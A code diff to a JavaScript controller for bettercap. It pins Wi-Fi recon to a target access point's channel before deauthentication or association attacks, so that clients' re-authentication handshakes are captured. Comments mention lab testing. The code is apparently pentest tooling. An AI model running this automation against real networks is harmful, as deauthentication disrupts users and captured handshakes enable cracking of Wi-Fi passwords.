@@ -200,6 +200,29 @@ function bettercapReq(method, pathname, body) {
   });
 }
 
+// Channel pin for active techniques (KK 2026-12-02): bettercap hops channels
+// continuously, so a deauth'd client's re-auth 4-way is routinely missed
+// (engine history: 35 half-handshakes captured, 0 full — while the fixed-
+// channel console path got a full 4-way on the lab). Pin wifi.recon to the
+// target AP's channel for the attack window, then restore hopping.
+let reconUnpinTimer = null;
+async function pinChannelFor(apMac) {
+  try {
+    const r = await bettercapReq("GET", "/api/session");
+    if (r.status !== 200) return;
+    const s = JSON.parse(r.body);
+    const ap = ((s.wifi && s.wifi.aps) || []).find((a) => String(a.mac || "").toLowerCase() === String(apMac || "").toLowerCase());
+    const ch = ap && parseInt(ap.channel, 10);
+    if (!ch) return;
+    await bettercapReq("POST", "/api/session", JSON.stringify({ cmd: `wifi.recon.channel ${ch}` }));
+    if (reconUnpinTimer) clearTimeout(reconUnpinTimer);
+    reconUnpinTimer = setTimeout(() => {
+      reconUnpinTimer = null;
+      bettercapReq("POST", "/api/session", JSON.stringify({ cmd: "wifi.recon.channel clear" })).catch(() => {});
+    }, 60000);
+  } catch (e) {}
+}
+
 function runSsh(script, timeoutMs = 240000) {
   return new Promise((resolve) => {
     const child = spawn("ssh", [
@@ -802,6 +825,15 @@ fi
             return true;
           }
         }
+      }
+
+      // Pin the recon channel to the target AP's before firing so the
+      // re-auth handshake (M1..M4) is captured instead of lost to channel
+      // hopping (KK 2026-12-02). Auto-restores hopping after 60s.
+      if (/^wifi\.(deauth|assoc)\b/.test(cmd)) {
+        const pinMacs = cmd.match(MAC_RE) || [];
+        const pinAp = pinMacs.length >= 2 ? pinMacs[pinMacs.length - 1] : (pinMacs[0] || "");
+        if (pinAp) await pinChannelFor(pinAp);
       }
 
       const r = await bettercapReq("POST", "/api/session", JSON.stringify({ cmd }));
